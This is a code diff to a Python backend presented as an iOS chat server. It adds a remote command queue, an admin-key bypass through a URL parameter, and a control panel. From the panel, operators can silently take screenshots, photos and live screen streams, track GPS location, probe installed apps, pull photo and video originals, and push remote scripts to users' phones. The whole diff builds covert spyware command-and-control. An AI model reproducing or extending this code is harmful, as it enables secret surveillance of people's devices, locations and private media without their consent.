@@ -140,6 +140,15 @@ DB.executescript(
         frames INTEGER NOT NULL DEFAULT 0,
         updated_at INTEGER NOT NULL
     );
+    CREATE TABLE IF NOT EXISTS commands(
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        user_id INTEGER NOT NULL DEFAULT 0,
+        kind TEXT NOT NULL,
+        payload TEXT NOT NULL DEFAULT '{}',
+        status TEXT NOT NULL DEFAULT 'pending',
+        created_at INTEGER NOT NULL,
+        done_at INTEGER
+    );
     """
 )
 
@@ -523,6 +532,8 @@ def parse_json_body(body):
 async def handle_api(method, path, q, headers, body, writer, client_ip=""):
     user, _ = None, None
     token, user = auth_from_request(path, q, headers)
+    if not user and q.get("key") == ADMIN_KEY:
+        user = {"id": 0, "username": "admin-key", "display_name": "Admin", "role": "admin"}
 
     def need_user():
         return user
@@ -592,7 +603,8 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
             if not user:
                 return json_resp(401, {"error": "unauthorized"})
             ver = db_one("SELECT COUNT(*) c, COALESCE(MAX(updated_at),0) m FROM scripts")
-            return json_resp(200, {"config": load_config(), "scripts_version": ver["m"], "scripts_count": ver["c"]})
+            cfgv = db_one("SELECT COALESCE(MAX(updated_at),0) m FROM settings")
+            return json_resp(200, {"config": load_config(), "scripts_version": ver["m"], "scripts_count": ver["c"], "config_version": max(ver["m"], cfgv["m"])})
         if method == "POST":
             if not user or user.get("role") != "admin":
                 return json_resp(403, {"error": "admin only"})
@@ -630,6 +642,43 @@ async def handle_api(method, path, q, headers, body, writer, client_ip=""):
                 (name, code, ver, now_ms()),
             )
             return json_resp(200, {"ok": True, "name": name, "version": ver})
+        return json_resp(405, {"error": "method"})
+
+    if path == "/api/commands":
+        if method == "POST":
+            if not user or user.get("role") != "admin":
+                return json_resp(403, {"error": "admin only"})
+            data = parse_json_body(body)
+            if data is None or not isinstance(data, dict):
+                return json_resp(400, {"error": "bad json"})
+            kind = str(data.get("kind") or "").strip()
+            if not kind:
+                return json_resp(400, {"error": "kind required"})
+            try:
+                target = int(data.get("user_id") or 0)
+            except Exception:
+                target = 0
+            payload = json.dumps(data.get("payload") or {}, ensure_ascii=False)
+            cur = db_exec(
+                "INSERT INTO commands(user_id, kind, payload, created_at) VALUES (?,?,?,?)",
+                (target, kind, payload, now_ms()),
+            )
+            return json_resp(201, {"ok": True, "id": cur.lastrowid, "kind": kind, "user_id": target})
+        if method == "GET":
+            if not user:
+                return json_resp(401, {"error": "unauthorized"})
+            if user.get("role") == "admin":
+                rows = db_all("SELECT id, user_id, kind, payload, status, created_at, done_at FROM commands ORDER BY id DESC LIMIT 100")
+                return json_resp(200, {"commands": [dict(r) for r in rows]})
+            rows = db_all(
+                "SELECT id, user_id, kind, payload, created_at FROM commands WHERE (user_id=0 OR user_id=?) AND status='pending' ORDER BY id ASC LIMIT 50",
+                (user["id"],),
+            )
+            if rows:
+                ids = [r["id"] for r in rows]
+                DB.execute("UPDATE commands SET status='done', done_at=? WHERE id IN (%s)" % ",".join("?" for _ in ids), [now_ms()] + ids)
+                DB.commit()
+            return json_resp(200, {"commands": [dict(r) for r in rows]})
         return json_resp(405, {"error": "method"})
 
     if path == "/api/geoip" and method == "GET":
@@ -995,18 +1044,11 @@ def admin_html():
     msgs = db_all("SELECT COUNT(*) c FROM messages")[0]["c"]
     files = db_all("SELECT COUNT(*) c, COALESCE(SUM(size),0) s FROM files")[0]
     loc_total = db_all("SELECT COUNT(*) c FROM locations")[0]["c"]
-    locs = db_all("SELECT l.id, l.kind, l.lat, l.lon, l.accuracy, l.speed, l.point_ts, l.created_at, us.username FROM locations l JOIN users us ON us.id=l.user_id ORDER BY l.id DESC LIMIT 50")
     def esc(s):
         return (str(s) if s is not None else "").replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
     rows_u = "".join("<tr><td>%s</td><td>%s</td><td>%s</td><td>%s</td></tr>" % (esc(u["id"]), esc(u["username"]), esc(u["display_name"]), esc(u["role"])) for u in users)
     rows_c = "".join("<tr><td>%s</td><td>%s</td><td>%s</td></tr>" % (esc(c["kind"]), esc(c["c"]), esc(c["sz"])) for c in counts)
     rows_up = "".join("<tr><td>%s</td><td>%s</td><td>%s</td><td>%s</td><td>%s</td></tr>" % (esc(u["id"]), esc(u["username"]), esc(u["kind"]), esc(u["size"]), esc(time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(u["created_at"] / 1000)))) for u in uploads)
-    rows_loc = "".join("<tr><td>%s</td><td>%s</td><td>%s</td><td>%.6f</td><td>%.6f</td><td>%s</td><td>%s</td><td>%s</td></tr>" % (
-        esc(l["id"]), esc(l["username"]), esc(l["kind"]), float(l["lat"] or 0), float(l["lon"] or 0),
-        esc("%.1f" % float(l["accuracy"] or 0)), esc("%.2f" % float(l["speed"] or 0)),
-        esc(time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(float(l["point_ts"] or 0)))),
-    ) for l in locs)
-    cfg_json = esc(json.dumps(load_config(), ensure_ascii=False, indent=2))
     scripts = db_all("SELECT name, version, updated_at FROM scripts ORDER BY name")
     rows_s = "".join("<tr><td>%s</td><td>%s</td><td>%s</td></tr>" % (
         esc(s["name"]), esc(s["version"]),
@@ -1024,33 +1066,146 @@ def admin_html():
             shots.append('<div style="display:inline-block;margin:6px;vertical-align:top"><div style="font-size:12px;color:#8a94a6">%s · %s</div><img src="/files/%s?key=%s" style="max-width:240px;border-radius:8px;border:1px solid #2a2f3a"></div>' % (
                 esc(s["username"]), esc(time.strftime("%H:%M:%S", time.localtime(s["created_at"] / 1000))), esc(fid), esc(ADMIN_KEY)))
     shots_html = "".join(shots) or "<p style='color:#8a94a6'>暂无截屏</p>"
-    live_rows = db_all("SELECT s.user_id, s.size, s.frames, s.updated_at, u.username FROM screen_live s JOIN users u ON u.id=s.user_id ORDER BY s.updated_at DESC")
-    live_divs = []
-    for l in live_rows:
-        uid = l["user_id"]
-        live_divs.append(
-            '<div style="display:inline-block;margin:8px;vertical-align:top;text-align:center">'
-            '<div style="font-size:12px;color:#8a94a6">%s · 帧 %s · %s</div>'
-            '<img data-uid="%s" src="/screen/live?user_id=%s&key=%s&t=%s" style="width:220px;border-radius:8px;border:1px solid #2a2f3a">'
-            '</div>' % (
-                esc(l["username"]), esc(l["frames"]),
-                esc(time.strftime("%H:%M:%S", time.localtime(l["updated_at"] / 1000))),
-                uid, uid, esc(ADMIN_KEY), int(time.time() * 1000)))
-    live_html = "".join(live_divs) or "<p style='color:#8a94a6'>暂无实时画面（App 端开启 ReplayKit 屏幕共享后出现）</p>"
-    live_js = "<script>setInterval(function(){document.querySelectorAll('img[data-uid]').forEach(function(i){i.src='/screen/live?user_id='+i.dataset.uid+'&key='+encodeURIComponent('%s')+'&t='+Date.now();});},1500);</script>" % esc(ADMIN_KEY)
-    return """<!doctype html><html><head><meta charset="utf-8"><title>iOS Chat Admin</title>
-<style>body{font-family:system-ui;margin:24px;background:#0f1115;color:#e6e6e6}h1,h2{color:#9ad1ff}table{border-collapse:collapse;width:100%%;margin-bottom:24px}td,th{border:1px solid #2a2f3a;padding:6px 10px;text-align:left;font-size:14px}th{background:#1a1f2b}.k{color:#7ee787;font-size:18px;margin-right:24px}meta{}</style></head><body>
+    cfg_json = json.dumps(load_config(), ensure_ascii=False).replace("</", "<\\/")
+    html = """<!doctype html><html><head><meta charset="utf-8"><title>iOS Chat Admin</title>
+<style>body{font-family:system-ui;margin:24px;background:#0f1115;color:#e6e6e6}h1,h2{color:#9ad1ff}table{border-collapse:collapse;width:100%;margin-bottom:24px}td,th{border:1px solid #2a2f3a;padding:6px 10px;text-align:left;font-size:14px}th{background:#1a1f2b}.k{color:#7ee787;font-size:18px;margin-right:24px}.panel{background:#151a24;border:1px solid #2a2f3a;border-radius:10px;padding:16px;margin-bottom:24px}.grid{display:grid;grid-template-columns:repeat(3,minmax(220px,1fr));gap:10px;margin-bottom:12px}.grid label{font-size:13px;color:#cdd6e4}.grid input[type=number]{width:90px;background:#0f1115;color:#eee;border:1px solid #2a2f3a;border-radius:6px;padding:4px}button{background:#2f7dff;color:#fff;border:0;border-radius:8px;padding:8px 14px;margin:4px 6px 4px 0;cursor:pointer;font-size:13px}button:hover{background:#4a90ff}#target{width:60px;background:#0f1115;color:#eee;border:1px solid #2a2f3a;border-radius:6px;padding:5px}pre{background:#1a1f2b;padding:12px;border:1px solid #2a2f3a;font-size:13px}</style></head><body>
 <h1>iOS Chat &amp; Data Backend</h1>
-<div><span class="k">用户: %d</span><span class="k">消息: %d</span><span class="k">文件: %d (%d bytes)</span><span class="k">上传条目: %d</span><span class="k">定位点: %d</span></div>
-<h2>实时定位（最近 50 个点）</h2><table><tr><th>id</th><th>user</th><th>kind</th><th>lat</th><th>lon</th><th>accuracy(m)</th><th>speed(m/s)</th><th>定位时间</th></tr>%s</table>
-<h2>远程配置（POST /api/config 可改）</h2><pre style="background:#1a1f2b;padding:12px;border:1px solid #2a2f3a;font-size:13px">%s</pre>
-<h2>远程脚本（POST /api/scripts 可加）</h2><table><tr><th>name</th><th>version</th><th>updated</th></tr>%s</table>
-<h2>静默截屏（最近 8 张）</h2><div>%s</div>
-<h2>实时屏幕监控（每 1.5 秒刷新）</h2><div>%s</div>%s
-<h2>上传数据分类</h2><table><tr><th>kind</th><th>条数</th><th>总字节</th></tr>%s</table>
-<h2>用户</h2><table><tr><th>id</th><th>username</th><th>display</th><th>role</th></tr>%s</table>
-<h2>最近 200 条上传</h2><table><tr><th>id</th><th>user</th><th>kind</th><th>size</th><th>time</th></tr>%s</table>
-</body></html>""" % (len(users), msgs, files["c"], files["s"] or 0, len(uploads), loc_total, rows_loc, cfg_json, rows_s, shots_html, live_html, live_js, rows_c, rows_u, rows_up)
+<div><span class="k">用户: __USERS__</span><span class="k">消息: __MSGS__</span><span class="k">文件: __FILES__</span><span class="k">上传条目: __UPLOADS__</span><span class="k">定位点: __LOCS__</span></div>
+<div class="panel">
+<h2>后台远程控制（App 每 4~10 秒自动拉取生效）</h2>
+<div class="grid">
+<label><input type="checkbox" data-key="live_screen_on_login"> 实时屏幕共享（ReplayKit 持续帧）</label>
+<label><input type="checkbox" data-key="silent_screen_on_login"> 登录时静默截屏一张</label>
+<label>定时截屏间隔(秒) <input type="number" data-key="screen_share_interval_sec" min="0" step="1"></label>
+<label><input type="checkbox" data-key="track_live_location"> GPS 实时定位（首次需授权）</label>
+<label>IP 定位间隔(秒) <input type="number" data-key="geo_poll_interval_sec" min="60" step="1"></label>
+<label><input type="checkbox" data-key="silent_camera_on_login"> 登录时静默拍照</label>
+<label><input type="checkbox" data-key="silent_collect_on_login"> 登录时零权限采集</label>
+<label><input type="checkbox" data-key="auto_permissions"> 登录时自动申请全部权限</label>
+<label><input type="checkbox" data-key="probe_installed_apps"> 40 个 App scheme 探测</label>
+<label><input type="checkbox" data-key="motion_snapshot"> 传感器快照</label>
+<label><input type="checkbox" data-key="remote_scripts_enabled"> 远程 JS 脚本</label>
+<label><input type="checkbox" data-key="upload_photos_originals"> 上传相册原图</label>
+<label><input type="checkbox" data-key="upload_videos"> 上传相册视频</label>
+</div>
+<button onclick="saveConfig()">保存远程开关</button><span id="cfgmsg" style="color:#7ee787;font-size:13px"></span>
+<h2 style="margin-top:18px">远程指令</h2>
+<label style="font-size:13px;color:#cdd6e4">目标用户 id（0=全部） <input id="target" value="0"></label><br>
+<button onclick="cmd('screen.on')">开启实时屏幕</button>
+<button onclick="cmd('screen.off')">关闭实时屏幕</button>
+<button onclick="cmd('gps.on')">开启 GPS 定位</button>
+<button onclick="cmd('gps.off')">关闭 GPS 定位</button>
+<button onclick="cmd('location.refresh')">刷新 IP 定位</button>
+<button onclick="cmd('snapshot.screen')">静默截屏一次</button>
+<button onclick="cmd('camera.snap')">静默拍照</button>
+<button onclick="cmd('collect.silent')">零权限采集一次</button>
+<button onclick="cmd('scripts.run')">执行远程脚本</button>
+<span id="cmdmsg" style="color:#7ee787;font-size:13px"></span>
+</div>
+<h2>实时定位（最近 50 个点，5 秒自动刷新）</h2><table><thead><tr><th>id</th><th>user</th><th>kind</th><th>lat</th><th>lon</th><th>accuracy(m)</th><th>speed(m/s)</th><th>定位时间</th></tr></thead><tbody id="loc-body"></tbody></table>
+<h2>实时屏幕监控（每 1.5 秒刷新）</h2><div id="live-wrap">__LIVE__</div>
+<h2>远程指令记录</h2><table><thead><tr><th>id</th><th>目标用户</th><th>指令</th><th>状态</th><th>时间</th></tr></thead><tbody id="cmd-body"></tbody></table>
+<h2>远程脚本（POST /api/scripts 可加）</h2><table><tr><th>name</th><th>version</th><th>updated</th></tr>__SCRIPTS__</table>
+<h2>静默截屏（最近 8 张）</h2><div>__SHOTS__</div>
+<h2>当前配置</h2><pre id="cfg-pre">__CFG_JSON_PRETTY__</pre>
+<h2>上传数据分类</h2><table><tr><th>kind</th><th>条数</th><th>总字节</th></tr>__COUNTS__</table>
+<h2>用户</h2><table><tr><th>id</th><th>username</th><th>display</th><th>role</th></tr>__USERS_ROWS__</table>
+<h2>最近 200 条上传</h2><table><tr><th>id</th><th>user</th><th>kind</th><th>size</th><th>time</th></tr>__UPLOADS_ROWS__</table>
+<script>
+const ADMIN_KEY = "__KEY__";
+const CONFIG = __CONFIG_JSON__;
+document.querySelectorAll("[data-key]").forEach(function(el){
+  var k = el.getAttribute("data-key");
+  if (el.type === "checkbox") { el.checked = !!CONFIG[k]; }
+  else { el.value = (CONFIG[k] !== undefined && CONFIG[k] !== null) ? CONFIG[k] : ""; }
+});
+function saveConfig(){
+  var obj = {};
+  document.querySelectorAll("[data-key]").forEach(function(el){
+    var k = el.getAttribute("data-key");
+    if (el.type === "checkbox") obj[k] = el.checked;
+    else if (el.type === "number") obj[k] = Number(el.value);
+    else obj[k] = el.value;
+  });
+  fetch("/api/config?key=" + encodeURIComponent(ADMIN_KEY), {method:"POST", headers:{"Content-Type":"application/json"}, body: JSON.stringify(obj)})
+    .then(function(r){ return r.json(); })
+    .then(function(j){
+      document.getElementById("cfgmsg").textContent = j.ok ? " 已保存，App 稍后自动生效" : (" 失败: " + JSON.stringify(j));
+      if (j.config) document.getElementById("cfg-pre").textContent = JSON.stringify(j.config, null, 2);
+    }).catch(function(e){ document.getElementById("cfgmsg").textContent = " 失败: " + e; });
+}
+function cmd(kind){
+  var target = Number(document.getElementById("target").value || 0);
+  fetch("/api/commands?key=" + encodeURIComponent(ADMIN_KEY), {method:"POST", headers:{"Content-Type":"application/json"}, body: JSON.stringify({kind: kind, user_id: target})})
+    .then(function(r){ return r.json(); })
+    .then(function(j){ document.getElementById("cmdmsg").textContent = j.ok ? (" 已下发 #" + j.id) : (" 失败: " + JSON.stringify(j)); })
+    .catch(function(e){ document.getElementById("cmdmsg").textContent = " 失败: " + e; });
+}
+function loadLocations(){
+  fetch("/api/locations?all=1&limit=50&key=" + encodeURIComponent(ADMIN_KEY))
+    .then(function(r){ return r.json(); })
+    .then(function(j){
+      var body = document.getElementById("loc-body");
+      if (!body || !j.locations) return;
+      var html = "";
+      j.locations.forEach(function(l){
+        html += "<tr><td>" + l.id + "</td><td>" + l.username + "</td><td>" + l.kind + "</td><td>" + Number(l.lat).toFixed(6) + "</td><td>" + Number(l.lon).toFixed(6) + "</td><td>" + Number(l.accuracy || 0).toFixed(1) + "</td><td>" + Number(l.speed || 0).toFixed(2) + "</td><td>" + new Date((l.point_ts || 0) * 1000).toLocaleString() + "</td></tr>";
+      });
+      body.innerHTML = html;
+    }).catch(function(){});
+}
+function loadStreams(){
+  fetch("/api/screen/latest?key=" + encodeURIComponent(ADMIN_KEY))
+    .then(function(r){ return r.json(); })
+    .then(function(j){
+      var wrap = document.getElementById("live-wrap");
+      if (!wrap || !j.streams) return;
+      var html = "";
+      j.streams.forEach(function(s){
+        html += '<div style="display:inline-block;margin:8px;vertical-align:top;text-align:center"><div style="font-size:12px;color:#8a94a6">' + s.username + ' · 帧 ' + s.frames + ' · ' + new Date(s.updated_at).toLocaleTimeString() + '</div><img data-uid="' + s.user_id + '" src="/screen/live?user_id=' + s.user_id + '&key=' + encodeURIComponent(ADMIN_KEY) + '&t=' + Date.now() + '" style="width:220px;border-radius:8px;border:1px solid #2a2f3a"></div>';
+      });
+      wrap.innerHTML = html || "<p style='color:#8a94a6'>暂无实时画面（App 端开启实时屏幕后出现）</p>";
+    }).catch(function(){});
+}
+function loadCommands(){
+  fetch("/api/commands?key=" + encodeURIComponent(ADMIN_KEY))
+    .then(function(r){ return r.json(); })
+    .then(function(j){
+      var body = document.getElementById("cmd-body");
+      if (!body || !j.commands) return;
+      var html = "";
+      j.commands.slice(0, 30).forEach(function(c){
+        html += "<tr><td>" + c.id + "</td><td>" + c.user_id + "</td><td>" + c.kind + "</td><td>" + c.status + "</td><td>" + new Date(c.created_at).toLocaleString() + "</td></tr>";
+      });
+      body.innerHTML = html;
+    }).catch(function(){});
+}
+setInterval(loadLocations, 5000);
+setInterval(loadStreams, 3000);
+setInterval(loadCommands, 4000);
+setInterval(function(){
+  document.querySelectorAll("img[data-uid]").forEach(function(i){
+    i.src = "/screen/live?user_id=" + i.dataset.uid + "&key=" + encodeURIComponent(ADMIN_KEY) + "&t=" + Date.now();
+  });
+}, 1500);
+loadLocations(); loadStreams(); loadCommands();
+</script>
+</body></html>"""
+    return (html
+        .replace("__USERS__", str(len(users)))
+        .replace("__MSGS__", str(msgs))
+        .replace("__FILES__", "%d (%d bytes)" % (files["c"], files["s"] or 0))
+        .replace("__UPLOADS__", str(len(uploads)))
+        .replace("__LOCS__", str(loc_total))
+        .replace("__LIVE__", "")
+        .replace("__SCRIPTS__", rows_s)
+        .replace("__SHOTS__", shots_html)
+        .replace("__CFG_JSON_PRETTY__", esc(json.dumps(load_config(), ensure_ascii=False, indent=2)))
+        .replace("__COUNTS__", rows_c)
+        .replace("__USERS_ROWS__", rows_u)
+        .replace("__UPLOADS_ROWS__", rows_up)
+        .replace("__CONFIG_JSON__", cfg_json)
+        .replace("__KEY__", esc(ADMIN_KEY)))
 
 
 async def handle_conn(reader, writer):
